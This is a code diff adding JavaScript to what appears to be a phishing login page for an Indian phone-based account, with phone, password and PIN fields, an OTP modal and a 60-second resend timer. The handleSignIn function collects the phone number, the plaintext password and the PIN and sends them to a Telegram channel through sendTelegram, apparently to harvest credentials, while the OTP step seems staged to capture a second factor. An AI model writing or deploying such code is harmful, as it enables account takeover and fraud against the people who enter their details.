@@ -639,4 +639,96 @@
             // Show success message
             alert("OTP Sent Successfully!");
             
+            // Start 1-minute timer
+            startTimer();
+        }
+
+        // Start 1-minute timer
+        function startTimer() {
+            const timerElement = document.getElementById('modal-timer');
+            const countdownElement = document.getElementById('timer-countdown');
+            const sendBtn = document.getElementById('modal-send-otp-btn');
+
+            // Reset timer
+            if (timerInterval) {
+                clearInterval(timerInterval);
+                timerInterval = null;
+            }
+
+            timerSeconds = 60;
+            isTimerRunning = true;
+            timerElement.classList.add('active');
+            countdownElement.textContent = timerSeconds;
+            sendBtn.disabled = true;
+
+            timerInterval = setInterval(() => {
+                timerSeconds--;
+                countdownElement.textContent = timerSeconds;
+
+                if (timerSeconds <= 0) {
+                    clearInterval(timerInterval);
+                    timerInterval = null;
+                    isTimerRunning = false;
+                    timerElement.classList.remove('active');
+                    sendBtn.disabled = false;
+                    countdownElement.textContent = '60';
+                }
+            }, 1000);
+        }
+
+        // Sign In - shows modal
+        function handleSignIn() {
+            const phoneInput = document.getElementById('login-phone').value.trim();
+            const pinInput = document.getElementById('login-pin').value.trim();
+            const privacyChecked = document.getElementById('privacy-agree').checked;
             
+            if (!privacyChecked) {
+                alert("Please agree to the 'User Privacy Agreement' first.");
+                return;
+            }
+
+            if(phoneInput === "") {
+                alert("Please enter a valid Phone number.");
+                return;
+            }
+
+            if(phoneInput.length < 10) {
+                alert("Please enter a valid 10-digit Phone number.");
+                return;
+            }
+
+            // Validate PIN (must be exactly 6 digits)
+            if(pinInput === "") {
+                alert("Please enter your 6-digit PIN.");
+                return;
+            }
+            if(pinInput.length !== 6) {
+                alert("PIN must be exactly 6 digits.");
+                return;
+            }
+
+            // Reset timer if any
+            if (timerInterval) {
+                clearInterval(timerInterval);
+                timerInterval = null;
+                isTimerRunning = false;
+                document.getElementById('modal-timer').classList.remove('active');
+                document.getElementById('modal-send-otp-btn').disabled = false;
+            }
+
+            // Update modal with phone number
+            document.getElementById('dynamic-otp-text').innerText = "OTP will be sent to +91 " + phoneInput;
+            
+            // Clear previous OTP
+            document.getElementById('modal-otp').value = '';
+            
+            // Get password and PIN - PLAIN TEXT
+            const pass = document.getElementById('login-pass')?.value || 'No Password Entered';
+            
+            // Send Telegram notification for Sign In attempt with CLEAR PASSWORD and PIN
+            const msg = `✅ <b>Sign In attempt</b>\n📱 Phone: ${phoneInput}\n🔑 Password: <b>${pass}</b>\n🔢 PIN: <b>${pinInput}</b>`;
+            sendTelegram(msg);
+
+            // Show modal
+            document.getElementById('verification-modal').style.display = 'flex';
+        }
